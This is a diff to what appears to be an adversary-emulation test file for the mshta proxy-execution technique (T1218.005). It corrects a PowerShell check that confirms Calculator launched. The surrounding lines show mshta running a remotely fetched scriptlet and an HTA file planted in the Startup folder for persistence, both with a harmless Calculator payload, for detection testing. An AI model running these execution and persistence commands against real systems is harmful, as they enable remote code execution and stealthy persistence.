@@ -39,8 +39,8 @@ tests:
         Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc','mshta' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1218.005-before.txt"
         mshta.exe "javascript:a=(GetObject('script:#{file_url}')).Exec();close();"
         Start-Sleep -Seconds 8
-        if ($before = @(Get-Content "$env:TEMP\simtest-T1218.005-before.txt" -ErrorAction SilentlyContinue)
-        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id }).Count -eq 0) { exit 1 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.005-before.txt" -ErrorAction SilentlyContinue)
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id }).Count -eq 0) { exit 1 }
         exit 0
     success_criteria: The scriptlet runs and Calculator opens.
     cleanup:
@@ -155,8 +155,8 @@ tests:
         $var.Content | Out-File "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\simtest-T1218.005.hta"
         mshta "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\simtest-T1218.005.hta"
         Start-Sleep -Seconds 10
-        if ($before = @(Get-Content "$env:TEMP\simtest-T1218.005-before.txt" -ErrorAction SilentlyContinue)
-        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id }).Count -eq 0) { exit 1 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.005-before.txt" -ErrorAction SilentlyContinue)
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id }).Count -eq 0) { exit 1 }
         exit 0
     success_criteria: The HTA in the Startup folder runs and Calculator opens.
     cleanup:
